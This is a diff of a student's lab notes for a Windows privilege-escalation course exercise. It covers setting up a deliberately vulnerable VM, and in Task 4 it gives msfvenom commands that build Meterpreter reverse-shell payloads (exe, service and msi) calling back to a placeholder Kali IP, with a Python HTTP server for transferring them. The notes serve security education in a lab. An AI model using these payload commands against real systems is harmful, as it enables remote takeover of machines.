@@ -29,3 +29,39 @@
 
 ### Task 2: Setup Vulnerable VM
 
+* Download the winlocalpriv_escalation.zip file from Canvas. Password for the archive is: 
+password
+* Unzip the file and open an elevated Powershell prompt, change to the directory of the unzipped file.
+* Run:
+`
+.\Setup-Lab.ps1 -BenignServicePath “./benign-service/benign-service.exe” -ExploitPayloadPath "exploit-payload/exploit-payload.exe" -LabUser "champuser"
+`
+
+
+### Task 2: Tech Journal Deliverables 
+* Document the bypass method.
+* Document the 10 vulnerabilities to explain how it elevates privileges. This should explain what specific weakness is being exploited.
+* Provide links to  resources that show how to exploit the vulnerabilities.
+* Write a short summary on how to exploit each vulnerability.
+* Write a short summary on how to fix each vulnerability.
+
+
+
+> Formatted with Claude
+
+### Task 3: Skipped due to WinPEAS not working
+
+### Task 4: Exploitation
+
+#### On Kali: 
+
+Creating the exe, svc, and msi rats:
+
+* Run `msfvenom -p windows/meterpreter/reverse_tcp LHOST=<KALI_IP> LPORT=4444 -f exe > payload_exe.exe`
+* Run `msfvenom -p windows/meterpreter/reverse_tcp LHOST=<KALI_IP> LPORT=5555 -f exe-service > payload_svc.exe`
+* Run `msfvenom -p windows/meterpreter/reverse_tcp LHOST=<KALI_IP> LPORT=6666 -f msi > payload_installer.msi`
+
+Transferring them to Windows Machine:
+
+* Run `python3 -m http.server 8000`
+* Navigate on your windows box to the Kali IP on port 8000 to download your files
